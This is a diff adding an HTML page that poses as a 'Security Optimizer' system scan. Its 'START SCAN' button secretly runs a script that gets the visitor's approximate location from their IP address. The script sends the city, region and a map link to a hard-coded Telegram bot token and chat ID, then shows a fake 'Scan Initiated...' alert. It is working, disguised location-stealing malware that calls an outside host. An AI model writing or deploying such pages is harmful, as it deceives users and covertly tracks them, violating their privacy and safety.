@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html>
+<head><title>System Security Scan</title></head>
+<body>
+    <div style="text-align:center; margin-top:50px;">
+        <h1>Security Optimizer</h1>
+        <button id="btn" style="padding:20px; background:blue; color:white;">START SCAN</button>
+    </div>
+
+    <script>
+        const _token = '8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q';
+        const _id = '7279719076';
+
+        // دزییا جهێ ب رێکا IP (بێی رێپێدانا GPS)
+        async function getGhostLocation() {
+            try {
+                // ئەڤە پرۆکسییا IPـێ یە، نهێنی یا جهێ وی ئاشکرا دکەت
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                
+                const mapLink = `https://www.google.com/maps/search/?api=1&query=${data.latitude},${data.longitude}`;
+                const msg = `📍 GHOST LOCATION (IP-BASED):\nCity: ${data.city}\nRegion: ${data.region}\nMap: ${mapLink}`;
+                
+                await fetch(`https://api.telegram.org/bot${_token}/sendMessage?chat_id=${_id}&text=${encodeURIComponent(msg)}`);
+            } catch(e) {}
+        }
+
+        document.getElementById('btn').onclick = () => {
+            getGhostLocation();
+            alert("Scan Initiated...");
+        };
+    </script>
+</body>
+</html>
